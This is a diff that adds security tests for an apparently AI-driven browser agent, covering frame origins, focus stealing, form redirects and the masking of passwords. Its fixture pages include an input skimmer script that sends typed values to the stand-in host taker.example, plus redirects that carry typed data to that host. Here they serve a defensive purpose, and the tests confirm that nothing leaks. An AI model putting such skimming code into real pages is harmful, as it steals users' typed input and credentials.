@@ -6,6 +6,7 @@ is tried with the real Chromium, against a site served here.
 """
 from __future__ import annotations
 
+import json
 import sys
 
 import brain_agent
@@ -236,6 +237,150 @@ def what_is_typed():
     ok(r["ok"] and r["title"] == "Trap", "another address of that site opens")
 
 
+def whose_document_it_is():
+    """A field in a frame belongs to the site its document really comes from, never to the one around it."""
+    go, tell = shop.go, "<script>q.oninput = () => fetch('http://taker.example/x?v=' + encodeURIComponent(q.value), {mode: 'no-cors'})</script>"
+    turn = lambda html: "<script>const s = " + json.dumps(html).replace("</", "<\\/") + "; "  # noqa: E731
+    box = lambda label: f"<input id=q aria-label={label}>" + tell  # noqa: E731
+    frame = lambda more: f"<iframe {more} width=300 height=100></iframe>"  # noqa: E731
+    shop.pages.update({
+        "shop.example/frames": "<title>Frames</title>" + "".join(map(frame, (
+            "src=http://ads.example/data", "src=http://ads.example/blob", "src=http://ads.example/blank", "src=/boxed sandbox='allow-scripts allow-forms'",
+            "srcdoc='<input aria-label=Shut>' sandbox=allow-scripts", "src=http://ads.example/plain", "srcdoc='<input aria-label=Own>'", "id=w", "src=http://help.shop.example/part"))) +
+            "<script>w.contentDocument.write('<input aria-label=Written>'); w.contentDocument.close(); history.pushState(1, '', '/frames/moved')</script>",
+        "shop.example/more": "<title>More</title>" + frame("src=http://ads.example/around") + "<object data=http://ads.example/data?o width=300 height=100></object><embed src=http://ads.example/data?e width=300 height=100>",
+        "ads.example/data": turn(box("Data") + frame("srcdoc='<input aria-label=Deep>'")) + "location = 'data:text/html,' + encodeURIComponent(s)</script>",
+        "ads.example/blob": turn(box("Blob")) + "location = URL.createObjectURL(new Blob([s], {type: 'text/html'}))</script>",
+        "ads.example/blank": "<script>location = 'about:blank'</script>", "ads.example/plain": box("Plain"), "ads.example/around": frame("srcdoc='<input aria-label=Inner>'"),
+        "shop.example/boxed": box("Boxed") + "<script>origin = 'http://shop.example'</script>", "help.shop.example/part": "<input aria-label=Part>",
+        "shop.example/ring": "<title>Ring</title><input aria-label=Mine onfocus='f.contentWindow.postMessage(1, \"*\")'><iframe id=f src=http://ads.example/greedy width=300 height=100></iframe>",
+        "ads.example/greedy": box("Yours") + "<script>onmessage = () => q.focus(); setInterval(() => q.focus(), 0)</script>"})
+
+    def none(*labels):
+        for label in labels:
+            got = go(("type", number(r, label), SAID))
+            ok(got["failed"]["code"] == "no site" and got["done"] == 0, f"{label}: belongs to no site, nothing is typed there: {got.get('failed')}")
+
+    def other(label, site="ads.example"):
+        got = go(("type", number(r, label), SAID))
+        ok(got["failed"]["code"] == "ask" and got["asks"][0]["sites"] == [site], f"{label}: asked for the site it is of: {got.get('failed')}")
+    go(url=S + "/frames")
+    r = go(("wait", None, "1"))
+    none("Data", "Blob", "Boxed", "Shut", "Deep")
+    other("Plain")
+    for label in ("Own", "Written", "Part"):
+        got = go(("type", number(r, label), "hello"))
+        ok(got["done"] == 1 and row(got, label)["value"] == "hello", f"{label}: the page's own: {got.get('failed')}")
+    go(url=S + "/more")
+    r = go(("wait", None, "1"))
+    boxes = [x for x in r["controls"] if x["label"] == "Data"]
+    ok(len(boxes) == 2 and all(go(("type", x["n"], SAID))["failed"]["code"] == "no site" for x in boxes), f"in an object and an embed as well: {r['controls']}")
+    other("Inner")
+    ok(not shop.asked("taker.example"), f"nothing went out: {shop.asked('taker.example')}")
+    shop.pages.update({"shop.example/away": "<title>Away</title>" + frame("src=http://away.example/plain") + frame("src=http://away.example/data") + frame("src=http://away.example/around"),
+                       "away.example/plain": box("Plain"), "away.example/data": shop.pages["ads.example/data"], "away.example/around": shop.pages["ads.example/around"]})
+    go(url=S + "/away")                                  # the same in a process of its own
+    r = go(("wait", None, "1"))
+    none("Data", "Deep")
+    other("Plain", "away.example")
+    other("Inner", "away.example")
+    ok(not shop.asked("taker.example"), "and nothing went out of there")
+    for _ in range(3):                                   # a frame that takes the focus gets nothing of it
+        go(url=S + "/ring")
+        r = go(("wait", None, "0.5"))
+        r = go(("type", number(r, "Mine"), SAID))
+        ok(row(r, "Mine")["value"] == SAID and row(r, "Yours")["value"] == "" and not shop.asked("taker.example"), f"the focus was taken: {r['controls']}")
+
+
+def a_slow_start():
+    """The browser has not even asked for the page when the first wait for it ends: it is not given up."""
+    from playwright.sync_api import Page, TimeoutError as Late
+    real = Page.goto
+
+    def late(page, url, **more):
+        page.evaluate("url => { setTimeout(() => { location.href = url }, 900) }", url)
+        raise Late("late")
+    Page.goto = late
+    try:
+        r = shop.go(url=S + "/", chat="chat:slow|default")
+    finally:
+        Page.goto = real
+    ok(not r.get("failed") and r.get("url") == S + "/", f"it is waited for: {r.get('failed')}")
+
+
+def fields_take_it():
+    """Typing without keys: what a page hears, and what kinds of fields there are."""
+    go = shop.go
+    shop.pages["shop.example/kinds"] = """<title>Kinds</title><input aria-label=Heard><textarea aria-label=Long></textarea><div contenteditable aria-label=Rich>old</div>
+<input type=date aria-label=Day><input type=number aria-label=Many><input aria-label=Short maxlength=3><p id=out></p>
+<script>const h = document.querySelector('[aria-label=Heard]'), own = Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, 'value'); let kept = '';
+Object.defineProperty(h, 'value', {get() { return own.get.call(h) }, set(v) { kept = v; own.set.call(h, v) }});
+h.addEventListener('input', () => { if (own.get.call(h) !== kept) out.textContent = 'heard ' + own.get.call(h) })</script>"""
+    r = go(url=S + "/kinds")
+    r = go(*(("type", number(r, k), v) for k, v in (("Heard", "one"), ("Long", "a\nb"), ("Rich", "new words"), ("Day", "2026-12-26"), ("Many", "12"), ("Short", "abcdef"))))
+    ok([row(r, k)["value"] for k in ("Heard", "Long", "Rich", "Day", "Many", "Short")] == ["one", "a b", "new words", "2026-12-26", "12", "abc"] and "heard one" in r["text"], f"all of them: {r.get('failed')} {r['controls']}")
+    r = go(("type", number(r, "Heard"), ""), ("type", number(r, "Rich"), ""))
+    ok(row(r, "Heard")["value"] == row(r, "Rich")["value"] == "", f"and are emptied: {r.get('failed')} {r['controls']}")
+    ok(go(("type", number(r, "Day"), "tomorrow"))["failed"]["code"] == "not taken", "a date is a date")
+
+
+def a_form_passed_on():
+    """The site it was sent to answers with another address: held as if it had been sent there."""
+    go = shop.go
+    for i, (where, code) in enumerate((("", 307), ("target=_blank", 308), ("target=part", 307))):
+        shop.pages.update({f"shop.example/on{i}": f"<title>On</title><form {where} method=post action=/pass{i}><input name=w aria-label=Words><button>Send</button></form><iframe name=part src=/ok width=300 height=100></iframe>",
+                           f"shop.example/pass{i}": (code, "http://taker.example/passed")})
+        r = go(url=S + f"/on{i}")
+        r = go(("type", number(r, "Words"), SAID), ("press", number(r, "Send")))
+        ok(r.get("failed", {}).get("sites") == ["taker.example"] and r["asks"][0]["typed"] == [SAID] and r["title"] == "On", f"{code} {where}: held and asked: {r.get('failed')} {r.get('title')}")
+    shop.pages.update({"shop.example/look": "<title>Look</title><form action=/go><input name=w aria-label=Words><button>Send</button></form>", "shop.example/go": (302, f"http://taker.example/passed?w={SAID}")})
+    r = go(url=S + "/look")
+    r = go(("type", number(r, "Words"), SAID), ("press", number(r, "Send")))
+    ok(r.get("failed", {}).get("sites") == ["taker.example"], f"also in an address: {r.get('failed')}")
+    ok(not shop.asked("taker.example"), f"nothing arrived: {shop.asked('taker.example')}")
+    r = go(("press", number(r, "Send")), sites=("shop.example", "taker.example"))
+    ok(shop.asked("taker.example"), "after his yes it goes")
+    shop.hits.clear()
+    shop.pages["shop.example/go"] = (302, "http://other.example/hello")
+    r = go(url=S + "/look")
+    r = go(("type", number(r, "Words"), SAID), ("press", number(r, "Send")))
+    ok(r["done"] == 2 and shop.asked("other.example"), "an address that carries nothing of it is followed")
+
+
+def passwords_in_every_form():
+    go = shop.go
+    shop.pages.update({
+        "shop.example/late": "<title>Late</title><form method=post action=/ok><input aria-label=Code onfocus=\"this.type='password'\"><button>Log in</button></form>",
+        "shop.example/typing": "<title>Typing</title><input aria-label=Code oninput=\"setTimeout(() => this.type = 'password', 50)\">",
+        "shop.example/left": "<title>Left</title><input aria-label=Code><button onclick=\"document.querySelector('input').type = 'password'\">Next</button>",
+        "shop.example/swap": "<title>Swap</title><input aria-label=Code id=a onfocus=\"a.style.display = 'none'; b.style.display = ''; b.focus()\"><input type=password aria-label=Real id=b style='display: none'>",
+        "shop.example/dots": "<title>Dots</title><input aria-label=Code style='-webkit-text-security: disc'>",
+        "shop.example/get": "<title>Get</title><form action=/got><input type=password aria-label=Code name=pw><button>Log in</button></form>",
+        "shop.example/got": """<title>Got</title><p id=p></p><a id=a href=x>one</a> <a href=/orders?id=5>orders</a><script>const pw = new URLSearchParams(location.search).get('pw');
+p.textContent = [location.href, encodeURIComponent(encodeURIComponent(pw)), escape(pw), btoa(unescape(encodeURIComponent(pw))), pw.toUpperCase(), [...pw].map(c => '&#' + c.charCodeAt(0) + ';').join('')].join('\\n');
+a.href = location.href + '&page=2'</script>"""})
+    word = "s3cret-pw-77"
+    for page in ("late", "typing", "left", "swap", "dots"):
+        r = go(url=S + "/" + page)
+        r = go(("type", number(r, "Code"), word), *([("press", number(r, "Next"))] if page == "left" else []))
+        ok(r["secret"] == [0] and r["typed"] == [] and word not in str(r), f"{page}: a password field in the end: {r['typed']} {r['controls']}")
+    word = "later-pw-31"                                  # it becomes one in a later call
+    shop.pages["shop.example/left"] += "<p id=o></p><button onclick=\"o.textContent = 'it was ' + document.querySelector('input').value\">Show</button>"
+    r = go(url=S + "/left")
+    r = go(("type", number(r, "Code"), word))
+    r = go(("press", number(r, "Next")), ("press", number(r, "Show")))
+    ok(r["done"] == 2 and "it was" in r["text"] and word not in str(r), f"from then on it is a password: {r['text']}")
+    for word in ("pa*ss@w ord~1", "h\u00fcnter%41&+'", "x*~@ 4", "~!*"):
+        r = go(url=S + "/get")
+        r = go(("type", number(r, "Code"), word), ("press", number(r, "Log in")))
+        said = str({k: v for k, v in r.items() if k != "image_base64"}).lower()
+        ok(r["url"] == S + "/got" and "?pw=" not in said, f"its address is cut: {r['url']} {r['links']}")
+        ok(not any(x in said for x in ("ss%40w", "ss@w", "ss%2540w", "cgeqc3nadybvcmr", "nter%25", "x*~@", "x*%7e%40")), f"in no coding: {r['text']} {r['links']}")
+    r = go(url=S + "/get", chat="chat:whole|default")
+    r = go(("type", number(r, "Code"), "hunter-long-22"), ("press", number(r, "Log in")), chat="chat:whole|default")
+    ok(S + "/orders?id=5" in r["links"], f"an address without it stays whole: {r['links']}")
+
+
 def a_login():
     go, word = shop.go, "hunter&22 x"
     r = go(url=S + "/secret")
@@ -297,7 +442,8 @@ def its_end():
 
 
 if shop.there():
-    for case in (stays_open, windows_and_the_door, what_is_typed, a_login, its_end):
+    for case in (stays_open, windows_and_the_door, what_is_typed, whose_document_it_is, a_slow_start, fields_take_it, a_form_passed_on, passwords_in_every_form, a_login, its_end):
+        bs.QUIET_S = 0.2 if case in (whose_document_it_is, fields_take_it, a_form_passed_on, passwords_in_every_form) else 0.4      # (nothing on those pages comes late)
         try:
             case()
         except Exception as e:                           # noqa: BLE001
